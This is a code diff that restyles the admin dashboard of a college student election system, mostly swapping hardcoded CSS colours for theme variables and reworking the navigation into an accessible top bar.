@@ -6,7 +6,6 @@ startSecureSession();
 requireAdminLogin();
 
 $csrfToken = csrfToken();
-$adminUsername = $_SESSION['admin_username'] ?? 'Admin';
 ?>
 <!DOCTYPE html>
 <html lang="en">
@@ -14,11 +13,11 @@ $adminUsername = $_SESSION['admin_username'] ?? 'Admin';
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
 <meta name="description" content="Aklan Catholic College student council election administration panel.">
-<link rel="icon" href="../assets/favicon.png" type="image/png">
+<link rel="icon" href="../assets/logo.png" type="image/png">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Sora:wght@500;600;700;800&family=Inter:wght@400;500;600;700;800&family=IBM+Plex+Mono:wght@500;600&display=swap" rel="stylesheet">
-<title>Admin Dashboard | School Elections</title>
+<title>accvote | Election office</title>
 <style>
 :root{
     /* Tells the browser which UA color palette to use for NATIVE widget
@@ -30,9 +29,9 @@ $adminUsername = $_SESSION['admin_username'] ?? 'Admin';
     --navy:#101828;
     --navy-2:#1d2939;
     --navy-3:#28374b;
-    --lime:#84cc16;
-    --lime-dark:#65a30d;
-    --lime-soft:#f0fdf4;
+    --lime:var(--brand-green-primary);
+    --lime-dark:var(--brand-green-hover);
+    --lime-soft:var(--accent-soft);
     /* Landing-page brand fonts carried inward (9.5 batch) */
     --font-display:'Sora',system-ui,sans-serif;
     --font-mono:'IBM Plex Mono',ui-monospace,monospace;
@@ -94,7 +93,6 @@ $adminUsername = $_SESSION['admin_username'] ?? 'Admin';
     --overlay:rgba(0,0,0,.65);
     --card-shadow:0 1px 2px rgba(0,0,0,.3), 0 10px 24px -14px rgba(0,0,0,.55);
     --card-shadow-hover:0 4px 12px rgba(0,0,0,.4), 0 18px 34px -16px rgba(0,0,0,.65);
-    --lime-soft:rgba(132,204,22,.12);
     --danger:#f87171;
 }
 
@@ -137,7 +135,7 @@ $adminUsername = $_SESSION['admin_username'] ?? 'Admin';
 /* Turnout meter — a fixed-width track so elections are comparable at a glance. */
 .meter{display:flex;align-items:center;gap:.55rem;min-width:140px;}
 .meter-track{flex:1;height:7px;min-width:64px;background:var(--surface-2);border-radius:999px;overflow:hidden;border:1px solid var(--line);}
-.meter-fill{height:100%;background:var(--lime-dark);border-radius:999px;}
+.meter-fill{height:100%;background:var(--brand-green-accent);border-radius:999px;}
 .meter-fill.low{background:var(--amber);}
 .meter-fill.none{background:var(--line-strong);}
 .meter-label{font-size:.8rem;font-weight:700;color:var(--ink);font-variant-numeric:tabular-nums;min-width:46px;text-align:right;}
@@ -182,24 +180,9 @@ $adminUsername = $_SESSION['admin_username'] ?? 'Admin';
 .report-row .who-none{color:var(--muted);font-style:italic;}
 /* "Reports & Export" lives outside the pill group, right-aligned; a darker
    shade marks it active while its view is open. */
-.reports-btn-active{background:var(--accent-dark);border-color:var(--accent-dark);}
-/* Report section picker (select + reorder before export) and the shared
-   press-hold drag handle used by the picker rows AND the wizard position
-   table. touch-action:none is what lets a finger drag rows instead of
-   scrolling the page. */
+.reports-btn-active{background:var(--brand-green-primary);border-color:var(--brand-green-primary);color:var(--on-accent);}
 .report-section-row{display:flex;align-items:center;gap:.6rem;padding:.5rem .65rem;border:1px solid var(--line);border-radius:8px;margin-bottom:.45rem;background:var(--input-bg);font-size:.88rem;}
 .report-section-row input[type="checkbox"]{width:16px;height:16px;flex:0 0 auto;}
-.drag-handle{cursor:grab;touch-action:none;user-select:none;-webkit-user-select:none;color:var(--muted);padding:0 .35rem;font-size:1rem;flex:0 0 auto;}
-.drag-handle:active{cursor:grabbing;}
-/* Grabbed row: lifted over its siblings while it follows the pointer
-   (the transform comes from JS so the row stays glued to the cursor). */
-.row-dragging{ position: relative; z-index: 60; box-shadow: 0 16px 30px -10px rgba(15,23,42,.4); will-change: transform; }
-.report-section-row.row-dragging{ background: var(--card); border-color: var(--accent); }
-#positionsTable tr.row-dragging td{ background: var(--input-bg); box-shadow: 0 16px 30px -10px rgba(15,23,42,.35); }
-/* Landing flash after the drop (settle), on div rows and table rows. */
-@keyframes rowSettle{ from{ background-color: rgba(132,204,22,.18); } to{ background-color: transparent; } }
-.row-settle{ animation: rowSettle .5s ease; }
-#positionsTable tr.row-settle td{ animation: rowSettle .5s ease; }
 
 *{box-sizing:border-box;}
 body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',system-ui,Roboto,sans-serif;background:var(--bg);color:var(--ink);-webkit-font-smoothing:antialiased;}
@@ -228,17 +211,6 @@ body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',system-ui,
 .sidebar nav a.active .nav-icon{color:#052e16;}
 .sidebar nav a.disabled{opacity:.4;cursor:not-allowed;}
 .sidebar nav a.disabled:hover{background:transparent;color:#94a3b8;}
-.sidebar .profile-section{
-    padding:1rem 1.25rem;border-top:1px solid rgba(255,255,255,.08);display:flex;align-items:center;gap:.75rem;
-    flex-shrink:0;background:transparent;
-}
-.sidebar .profile-section .avatar{
-    width:38px;height:38px;border-radius:11px;background:var(--navy-3);color:#e2e8f0;border:1px solid rgba(255,255,255,.08);
-    display:flex;align-items:center;justify-content:center;font-weight:700;font-size:.95rem;flex-shrink:0;
-}
-.sidebar .profile-section .user-info{flex:1;overflow:hidden;}
-.sidebar .profile-section .user-info .name{font-weight:600;color:#fff;font-size:.88rem;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;}
-.sidebar .profile-section .user-info .role{font-size:.72rem;color:#64748b;}
 .sidebar .logout-link{padding:.5rem .75rem .75rem;border-top:1px solid rgba(255,255,255,.08);flex-shrink:0;background:transparent;}
 .sidebar .logout-link a{display:flex;align-items:center;gap:.75rem;padding:.65rem .85rem;color:#f87171;text-decoration:none;cursor:pointer;font-size:.88rem;font-weight:500;border-radius:10px;transition:background .15s;}
 .sidebar .logout-link a:hover{background:rgba(248,113,113,.12);text-decoration:none;}
@@ -278,8 +250,8 @@ body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',system-ui,
     text-decoration:none;cursor:pointer;white-space:nowrap;
 }
 .btn:active{transform:scale(.98);}
-.btn-primary{background:var(--lime);color:#0a2e0a;border-color:var(--lime);box-shadow:0 2px 8px -2px rgba(132,204,22,.5);}
-.btn-primary:hover{background:var(--lime-dark);border-color:var(--lime-dark);color:#fff;}
+.btn-primary{background:var(--brand-green-primary);color:var(--on-accent);border-color:var(--brand-green-primary);box-shadow:none;}
+.btn-primary:hover{background:var(--brand-green-hover);border-color:var(--brand-green-hover);color:var(--on-accent);}
 .btn-primary:disabled{opacity:.5;cursor:not-allowed;box-shadow:none;}
 .btn-secondary{background:var(--surface);color:var(--ink);border-color:var(--line-strong);}
 .btn-secondary:hover{background:var(--surface-hover);border-color:#94a3b8;}
@@ -307,20 +279,18 @@ body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',system-ui,
     font-size:.78rem;font-weight:600;cursor:pointer;transition:.15s;white-space:nowrap;
 }
 .view-switch button:hover{color:var(--ink);}
-.view-switch button.selected{background:var(--navy);color:#fff;box-shadow:0 1px 3px rgba(16,24,40,.18);}
-/* Dark mode: navy #101828 sits on the near-black track and disappears -
-   the selected segment becomes a visibly raised navy-2 slab instead. */
-[data-theme="dark"] .view-switch button.selected{background:var(--navy-2);color:#fff;box-shadow:0 1px 4px rgba(0,0,0,.45);border:1px solid var(--line-strong);}
+.view-switch button.selected{background:var(--brand-green-primary);color:var(--on-accent);box-shadow:none;}
+[data-theme="dark"] .view-switch button.selected{background:var(--brand-green-primary);color:var(--on-accent);box-shadow:none;border:1px solid var(--brand-green-primary);}
 .alert{padding:.9rem 1rem;border-radius:var(--radius-sm);margin-bottom:1rem;font-size:.9rem;display:flex;align-items:flex-start;gap:.6rem;}
 .alert-success{background:#ecfdf3;color:#065f46;border:1px solid #d1fae5;}
 .alert-error{background:#fef2f2;color:#991b1b;border:1px solid #fee2e2;}
 .alert-info{background:#eff6ff;color:#1e40af;border:1px solid #dbeafe;}
 .alert-warning{background:#fffbeb;color:#92400e;border:1px solid #fde68a;}
 .progress-bar-track{background:#eef1f6;border-radius:20px;height:8px;overflow:hidden;margin-top:.3rem;}
-.progress-bar-fill{background:linear-gradient(90deg,var(--lime-dark),var(--lime));height:100%;border-radius:20px;transition:width .4s ease;}
+.progress-bar-fill{background:var(--brand-green-accent);height:100%;border-radius:20px;transition:width .4s ease;}
 
-.status-large{display:inline-flex;align-items:center;gap:.5rem;font-size:.75rem;font-weight:700;letter-spacing:.04em;text-transform:uppercase;color:#15803d;background:rgba(34,197,94,.12);padding:.4rem .85rem .4rem .7rem;border-radius:999px;line-height:1;}
-.status-large .status-dot{width:8px;height:8px;border-radius:50%;background:#22c55e;flex-shrink:0;}
+.status-large{display:inline-flex;align-items:center;gap:.5rem;font-size:.75rem;font-weight:700;letter-spacing:.04em;text-transform:uppercase;color:var(--success);background:var(--success-soft);padding:.4rem .85rem .4rem .7rem;border-radius:999px;line-height:1;}
+.status-large .status-dot{width:8px;height:8px;border-radius:50%;background:var(--success);flex-shrink:0;}
 .status-large.closed{color:#b91c1c;background:rgba(239,68,68,.1);}
 .status-large.closed .status-dot{background:#ef4444;}
 .status-large.paused{color:#92400e;background:rgba(245,158,11,.15);}
@@ -361,7 +331,7 @@ body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',system-ui,
 /* Left-edge accent color echoes the status badge, so a card reads its
    status at a glance even before you get to the badge text — and ties
    visually back to its group header below. */
-.election-card.status-ongoing{border-top-color:#22c55e;}
+.election-card.status-ongoing{border-top-color:var(--success);}
 .election-card.status-paused{border-top-color:#f59e0b;}
 .election-card.status-scheduled{border-top-color:#6366f1;}
 .election-card.status-draft{border-top-color:#94a3b8;}
@@ -373,7 +343,7 @@ body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',system-ui,
 .election-group-header{display:flex;align-items:center;gap:.55rem;margin:1.9rem 0 .85rem;}
 .election-group-header:first-of-type{margin-top:.25rem;}
 .election-group-header .dot{width:9px;height:9px;border-radius:50%;flex-shrink:0;}
-.election-group-header .dot.ongoing{background:#22c55e;}
+.election-group-header .dot.ongoing{background:var(--success);}
 .election-group-header .dot.paused{background:#f59e0b;}
 .election-group-header .dot.scheduled{background:#6366f1;}
 .election-group-header .dot.draft{background:#94a3b8;}
@@ -400,10 +370,10 @@ body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',system-ui,
    / ELOGO_PLACEHOLDER_SVG below), which uses currentColor so it reads
    correctly in both light and dark mode without a separate asset. */
 .election-logo-badge{
-    width:44px;height:44px;border-radius:50%;background:var(--surface-2);border:1px solid var(--line);
+    width:44px;height:44px;padding:0;border-radius:50%;background:var(--surface-2);border:1px solid var(--line);
     display:flex;align-items:center;justify-content:center;flex-shrink:0;overflow:hidden;
 }
-.election-logo-badge .elogo-img{width:100%;height:100%;object-fit:cover;background:#fff;}
+.election-logo-badge .elogo-img{display:block;width:100%;height:100%;padding:0;border-radius:50%;object-fit:cover;background:transparent;}
 .election-logo-badge .elogo-placeholder{width:55%;height:55%;color:var(--muted);}
 .logo-upload-row{display:flex;align-items:center;gap:1rem;flex-wrap:wrap;}
 .logo-upload-row .election-logo-badge{width:64px;height:64px;}
@@ -439,7 +409,7 @@ body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',system-ui,
     transition:.15s;
 }
 .type-choice:hover{border-color:#bbf7d0;}
-.type-choice.selected{border-color:var(--lime);background:#f7fee7;}
+.type-choice.selected{border-color:var(--brand-green-primary);background:var(--accent-soft);}
 .type-choice .tc-icon{font-size:2rem;margin-bottom:.5rem;}
 .type-choice h3{margin:.2rem 0;color:var(--ink);}
 .type-choice p{color:var(--muted);font-size:.85rem;margin:0;}
@@ -458,7 +428,7 @@ body{margin:0;font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',system-ui,
 .toggle-switch{display:inline-flex;align-items:center;gap:.6rem;cursor:pointer;user-select:none;}
 .toggle-switch .track{width:42px;height:24px;border-radius:999px;background:#cbd5e1;position:relative;transition:.2s;flex-shrink:0;}
 .toggle-switch .track::after{content:'';position:absolute;top:3px;left:3px;width:18px;height:18px;border-radius:50%;background:#fff;transition:.2s;}
-.toggle-switch.on .track{background:var(--lime);}
+.toggle-switch.on .track{background:var(--brand-green-primary);}
 .toggle-switch.on .track::after{left:21px;}
 
 .party-input-list{display:flex;flex-direction:column;gap:.6rem;margin-top:.75rem;}
@@ -500,22 +470,16 @@ table.pos-table input, table.pos-table select{width:100%;padding:.4rem .5rem;bor
 .throttle-info strong{font-size:.82rem}
 .throttle-id{font-family:var(--font-mono);font-size:.72rem;color:var(--muted);overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
 .throttle-count{font-size:.75rem;color:var(--muted);white-space:nowrap}
-/* Batch A4: maintenance card in Settings */
-.maintenance-row{display:flex;align-items:center;gap:.75rem;padding:.6rem 0;border-top:1px solid var(--line)}
-.maintenance-row:first-of-type{border-top:none}
-.mt-info{display:flex;flex-direction:column;gap:.1rem;flex:1;min-width:0}
-.mt-info strong{font-size:.82rem}
-.mt-count{font-size:.72rem;color:var(--muted);font-family:var(--font-mono)}
 /* Batch B1: admin accounts card */
 .adminacct-row{display:flex;align-items:center;gap:.75rem;padding:.6rem 0;border-top:1px solid var(--line)}
 .adminacct-row:first-of-type{border-top:none}
 .adminacct-info{display:flex;flex-direction:column;gap:.1rem;flex:1;min-width:0}
 .adminacct-info strong{font-size:.85rem}
-.you-badge{font-size:.65rem;background:var(--lime);color:#1a2e05;padding:.1rem .45rem;border-radius:99px;margin-left:.4rem;vertical-align:middle;font-weight:700;letter-spacing:.04em}
+.you-badge{font-size:.65rem;background:var(--brand-green-primary);color:var(--on-accent);padding:.1rem .45rem;border-radius:99px;margin-left:.4rem;vertical-align:middle;font-weight:700;letter-spacing:.04em}
 .adminacct-meta{font-size:.72rem;color:var(--muted);font-family:var(--font-mono);overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
 .adminacct-add{flex-wrap:wrap}
 .log-item{position:relative;}
-.log-item .log-dot{width:7px;height:7px;border-radius:50%;background:var(--lime);flex-shrink:0;margin-top:.4rem;}
+.log-item .log-dot{width:7px;height:7px;border-radius:50%;background:var(--brand-green-accent);flex-shrink:0;margin-top:.4rem;}
 
 .coming-soon{background:var(--surface);border-radius:var(--radius-md);border:1px solid var(--line);padding:3rem 2rem;text-align:center;color:var(--muted);box-shadow:var(--card-shadow);}
 .coming-soon .cs-icon{font-size:2.5rem;margin-bottom:.75rem;}
@@ -538,7 +502,7 @@ table.students-table tr:hover td{background:var(--surface-hover);}
 /* Compact pills so status text fits the fixed columns without scrolling */
 .students-table .status-pill{padding:.2rem .45rem;font-size:.68rem;gap:.25rem;}
 .status-pill{display:inline-flex;align-items:center;gap:.35rem;font-size:.72rem;font-weight:700;padding:.28rem .65rem;border-radius:999px;white-space:nowrap;}
-.status-pill.voted{color:#15803d;background:rgba(34,197,94,.12);}
+.status-pill.voted{color:var(--success);background:var(--success-soft);}
 .status-pill.not-voted{color:#b45309;background:rgba(245,158,11,.12);}
 .status-pill.active{color:#1e40af;background:rgba(59,130,246,.12);}
 .status-pill.suspended{color:#b91c1c;background:rgba(239,68,68,.1);}
@@ -711,7 +675,7 @@ html,body{overflow-x:hidden;}
 @keyframes toastOut{to{opacity:0;transform:translateX(12px);}}
 .toast .toast-icon{width:20px;height:20px;flex-shrink:0;border-radius:50%;display:flex;align-items:center;justify-content:center;}
 .toast .toast-icon svg{width:12px;height:12px;}
-.toast.success .toast-icon{background:#dcfce7;color:#15803d;}
+.toast.success .toast-icon{background:var(--success-soft);color:var(--success);}
 .toast.error .toast-icon{background:#fee2e2;color:#dc2626;}
 .toast.info .toast-icon{background:#dbeafe;color:#2563eb;}
 .toast.warning .toast-icon{background:#fef3c7;color:#b45309;}
@@ -722,7 +686,7 @@ html,body{overflow-x:hidden;}
 /* ================= MODAL ================= */
 .modal-overlay{position:fixed;inset:0;background:rgba(15,23,42,.5);z-index:3900;display:flex;align-items:center;justify-content:center;padding:1.25rem;animation:modalFade .15s ease;}
 @keyframes modalFade{from{opacity:0;}to{opacity:1;}}
-.modal-box{background:var(--surface);border-radius:var(--radius-md);box-shadow:0 24px 60px -20px rgba(15,23,42,.5);max-width:420px;width:100%;padding:1.5rem;animation:modalPop .18s ease;}
+.modal-box{background:var(--surface);border-radius:var(--radius-md);box-shadow:none;max-width:420px;width:100%;padding:1.5rem;animation:modalPop .18s ease;}
 @keyframes modalPop{from{opacity:0;transform:scale(.96) translateY(6px);}to{opacity:1;transform:none;}}
 .modal-box .modal-icon{width:44px;height:44px;border-radius:12px;display:flex;align-items:center;justify-content:center;margin-bottom:.9rem;}
 .modal-box .modal-icon.danger{background:#fee2e2;color:#dc2626;}
@@ -764,7 +728,7 @@ html,body{overflow-x:hidden;}
 .getting-started p{margin:0 0 1.5rem;color:#94a3b8;font-size:.9rem;max-width:520px;}
 .gs-steps{display:grid;grid-template-columns:repeat(auto-fit,minmax(220px,1fr));gap:1rem;}
 .gs-step{background:rgba(255,255,255,.06);border:1px solid rgba(255,255,255,.1);border-radius:12px;padding:1.1rem;}
-.gs-step .gs-num{width:26px;height:26px;border-radius:8px;background:var(--lime);color:#052e16;font-weight:800;font-size:.8rem;display:flex;align-items:center;justify-content:center;margin-bottom:.6rem;}
+.gs-step .gs-num{width:26px;height:26px;border-radius:8px;background:var(--brand-green-primary);color:var(--on-accent);font-weight:800;font-size:.8rem;display:flex;align-items:center;justify-content:center;margin-bottom:.6rem;}
 .gs-step h4{margin:0 0 .3rem;font-size:.92rem;}
 .gs-step p{margin:0 0 .8rem;font-size:.8rem;color:#94a3b8;}
 
@@ -815,26 +779,26 @@ html,body{overflow-x:hidden;}
    saturated text color for contrast on a WHITE card, so each needs an
    explicit dark-mode pairing (higher-opacity tint + a lighter text tone)
    to stay readable on a dark card instead of just going muddy. */
-[data-theme="dark"] .alert-success{background:rgba(34,197,94,.14);color:#4ade80;border-color:rgba(34,197,94,.3);}
+[data-theme="dark"] .alert-success{background:var(--success-soft);color:var(--success);border-color:color-mix(in srgb, var(--success) 30%, transparent);}
 [data-theme="dark"] .alert-error{background:rgba(239,68,68,.14);color:#f87171;border-color:rgba(239,68,68,.3);}
 [data-theme="dark"] .alert-info{background:rgba(59,130,246,.14);color:#60a5fa;border-color:rgba(59,130,246,.3);}
 [data-theme="dark"] .alert-warning{background:rgba(245,158,11,.14);color:#fbbf24;border-color:rgba(245,158,11,.3);}
 
-[data-theme="dark"] .status-large{color:#4ade80;background:rgba(34,197,94,.16);}
+[data-theme="dark"] .status-large{color:var(--success);background:var(--success-soft);}
 [data-theme="dark"] .status-large.closed{color:#f87171;background:rgba(239,68,68,.16);}
 [data-theme="dark"] .status-large.paused{color:#fbbf24;background:rgba(245,158,11,.18);}
 [data-theme="dark"] .status-large.scheduled{color:#a5b4fc;background:rgba(99,102,241,.18);}
 [data-theme="dark"] .status-large.draft{color:#cbd5e1;background:rgba(148,163,184,.18);}
 
-[data-theme="dark"] .status-pill.voted{color:#4ade80;background:rgba(34,197,94,.16);}
+[data-theme="dark"] .status-pill.voted{color:var(--success);background:var(--success-soft);}
 [data-theme="dark"] .status-pill.not-voted{color:#fbbf24;background:rgba(245,158,11,.16);}
-[data-theme="dark"] .status-pill.active{color:#60a5fa;background:rgba(59,130,246,.16);}
+[data-theme="dark"] .status-pill.active{color:var(--success);background:var(--success-soft);}
 [data-theme="dark"] .status-pill.suspended{color:#f87171;background:rgba(239,68,68,.16);}
 [data-theme="dark"] .status-pill.unregistered{color:#94a3b8;background:rgba(148,163,184,.16);}
 [data-theme="dark"] .status-pill.normal{color:#cbd5e1;background:rgba(148,163,184,.18);}
 
 [data-theme="dark"] .toast{color:var(--ink);}
-[data-theme="dark"] .toast.success .toast-icon{background:rgba(34,197,94,.18);color:#4ade80;}
+[data-theme="dark"] .toast.success .toast-icon{background:var(--success-soft);color:var(--success);}
 [data-theme="dark"] .toast.error .toast-icon{background:rgba(239,68,68,.18);color:#f87171;}
 [data-theme="dark"] .toast.info .toast-icon{background:rgba(59,130,246,.18);color:#60a5fa;}
 [data-theme="dark"] .toast.warning .toast-icon{background:rgba(245,158,11,.18);color:#fbbf24;}
@@ -842,19 +806,18 @@ html,body{overflow-x:hidden;}
 [data-theme="dark"] .modal-box .modal-icon.danger{background:rgba(239,68,68,.16);color:#f87171;}
 [data-theme="dark"] .modal-box .modal-icon.neutral{background:rgba(59,130,246,.16);color:#60a5fa;}
 
-[data-theme="dark"] .skeleton{background:linear-gradient(90deg,#182238 25%,#212e48 37%,#182238 63%);background-size:400% 100%;}
+[data-theme="dark"] .skeleton{background:linear-gradient(90deg,#181b1e 25%,#202428 37%,#181b1e 63%);background-size:400% 100%;}
 
 /* MUST stay opaque: this class lands on <select> too, and Chrome
    propagates the select's color (near-white --ink) to the native dropdown
    popup while a translucent background can't be composited there — the
    popup falls back to a near-white surface → invisible white-on-white
-   options. #211b28 is the old rgba(239,68,68,.08) wash pre-composited over
-   --input-bg (#0f1726), so the tint looks identical but survives the
-   popup. Alpha < 1 here re-breaks the Faculty dropdown. */
-[data-theme="dark"] .field-invalid{border-color:#f87171 !important;background:#211b28;}
+   options. #202428 is a neutral invalid surface over --input-bg (#181b1e).
+   Alpha < 1 here re-breaks the Faculty dropdown. */
+[data-theme="dark"] .field-invalid{border-color:#f87171 !important;background:#202428;}
 [data-theme="dark"] .field-error-msg{color:#f87171;}
 
-[data-theme="dark"] .type-choice.selected{background:rgba(132,204,22,.1);}
+[data-theme="dark"] .type-choice.selected{background:var(--accent-soft);}
 /* OFF-state toggle track was hardcoded light gray (#cbd5e1) — a bright
    pill on the dark card. Dark slate keeps the white thumb readable. */
 [data-theme="dark"] .toggle-switch .track{background:#475569;}
@@ -870,6 +833,9 @@ body,.sidebar,.card,.stat-box,.election-card,.wizard-section,.students-table-wra
     transition:background-color .18s ease, color .18s ease, border-color .18s ease;
 }
 </style>
+<link rel="stylesheet" href="<?= assetV('assets/theme.css', '../') ?>">
+<link rel="stylesheet" href="<?= assetV('assets/admin-overrides.css', '../') ?>">
+<script src="<?= assetV('assets/date-format.js', '../') ?>"></script>
 <script>
 // Applied synchronously, before the body renders, so the page never
 // flashes light-then-dark (or vice versa) on load. The transitions
@@ -899,50 +865,51 @@ body,.sidebar,.card,.stat-box,.election-card,.wizard-section,.students-table-wra
 <script src="https://cdnjs.cloudflare.com/ajax/libs/Chart.js/4.4.1/chart.umd.min.js" integrity="sha384-bs/nf9FbdNouRbMiFcrcZfLXYPKiPaGVGplVbv7dLGECccEXDW+S3zjqSKR5ZEaD" crossorigin="anonymous" defer></script>
 </head>
 <body>
+<a class="skip-link" href="#main-content">Skip to administration workspace</a>
 
 <!-- ================= APP SHELL ================= -->
 <div id="appShell">
     <div class="sidebar-overlay" id="sidebarOverlay"></div>
 
-    <div class="sidebar" id="sidebar">
+    <header class="admin-topbar" id="sidebar">
+        <button class="hamburger" id="hamburgerBtn" type="button" aria-label="Open administration navigation" aria-controls="adminNavigation" aria-expanded="false">☰</button>
         <div class="logo-area">
-            <div class="badge"><img src="../assets/logo.png" alt="Aklan Catholic College logo"></div>
-            <h2>Election Admin</h2>
-            <div class="tag">Control Panel</div>
+            <div class="brand-lockup">
+                <span class="brand-mark"><img src="../assets/logo.png" alt="Aklan Catholic College logo" width="34" height="34"></span>
+                <h2>accvote</h2>
+            </div>
         </div>
-        <nav>
-            <a data-panel="dashboard" class="nav-link active" onclick="showPanel('dashboard')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="7" height="7" rx="1.5"/><rect x="14" y="3" width="7" height="7" rx="1.5"/><rect x="14" y="14" width="7" height="7" rx="1.5"/><rect x="3" y="14" width="7" height="7" rx="1.5"/></svg></span> Dashboard</a>
-            <a data-panel="election" class="nav-link" onclick="showPanel('election')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="2.5"/><path d="M7.5 12l3 3 6-6.5"/></svg></span> Election</a>
-            <a data-panel="students" class="nav-link" onclick="showPanel('students')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"/><circle cx="9" cy="7" r="4"/><path d="M23 21v-2a4 4 0 0 0-3-3.87"/><path d="M16 3.13a4 4 0 0 1 0 7.75"/></svg></span> Students</a>
-            <a data-panel="results" class="nav-link" onclick="showPanel('results')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="18" y1="20" x2="18" y2="10"/><line x1="12" y1="20" x2="12" y2="4"/><line x1="6" y1="20" x2="6" y2="14"/></svg></span> Results</a>
-            <a data-panel="archive" class="nav-link" onclick="showPanel('archive')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="21 8 21 21 3 21 3 8"/><rect x="1" y="3" width="22" height="5" rx="1"/><line x1="10" y1="12" x2="14" y2="12"/></svg></span> Archive</a>
-            <a data-panel="logs" class="nav-link" onclick="showPanel('logs')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="9"/><polyline points="12 7 12 12 15.5 14"/></svg></span> Logs</a>
-            <a data-panel="settings" class="nav-link" onclick="showPanel('settings')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="3"/><path d="M19.4 15a1.65 1.65 0 0 0 .33 1.82l.06.06a2 2 0 1 1-2.83 2.83l-.06-.06a1.65 1.65 0 0 0-1.82-.33 1.65 1.65 0 0 0-1 1.51V21a2 2 0 0 1-4 0v-.09A1.65 1.65 0 0 0 9 19.4a1.65 1.65 0 0 0-1.82.33l-.06.06a2 2 0 1 1-2.83-2.83l.06-.06a1.65 1.65 0 0 0 .33-1.82 1.65 1.65 0 0 0-1.51-1H3a2 2 0 0 1 0-4h.09A1.65 1.65 0 0 0 4.6 9a1.65 1.65 0 0 0-.33-1.82l-.06-.06a2 2 0 1 1 2.83-2.83l.06.06a1.65 1.65 0 0 0 1.82.33H9a1.65 1.65 0 0 0 1-1.51V3a2 2 0 0 1 4 0v.09a1.65 1.65 0 0 0 1 1.51 1.65 1.65 0 0 0 1.82-.33l.06-.06a2 2 0 1 1 2.83 2.83l-.06.06a1.65 1.65 0 0 0-.33 1.82V9a1.65 1.65 0 0 0 1.51 1H21a2 2 0 0 1 0 4h-.09a1.65 1.65 0 0 0-1.51 1z"/></svg></span> Settings</a>
+        <nav aria-label="Administration" id="adminNavigation">
+            <a data-panel="dashboard" class="nav-link active" aria-current="page" onclick="showPanel('dashboard')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="7" height="7" rx="1.5"/><rect x="14" y="3" width="7" height="7" rx="1.5"/><rect x="14" y="14" width="7" height="7" rx="1.5"/><rect x="3" y="14" width="7" height="7" rx="1.5"/></svg></span>Overview</a>
+            <a data-panel="election" class="nav-link" onclick="showPanel('election')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="3" y="3" width="18" height="18" rx="2.5"/><path d="M7.5 12l3 3 6-6.5"/></svg></span>Elections</a>
+            <a data-panel="students" class="nav-link" onclick="showPanel('students')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M17 21v-2a4 4 0 0 0-4-4H5a4 4 0 0 0-4 4v2"/><circle cx="9" cy="7" r="4"/><path d="M23 21v-2a4 4 0 0 0-3-3.87"/><path d="M16 3.13a4 4 0 0 1 0 7.75"/></svg></span>Students</a>
+            <a data-panel="results" class="nav-link" onclick="showPanel('results')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><line x1="18" y1="20" x2="18" y2="10"/><line x1="12" y1="20" x2="12" y2="4"/><line x1="6" y1="20" x2="6" y2="14"/></svg></span>Results & Reports</a>
+            <a data-panel="logs" class="nav-link" onclick="showPanel('logs')"><span class="nav-icon"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="9"/><polyline points="12 7 12 12 15.5 14"/></svg></span>Logs & Activity</a>
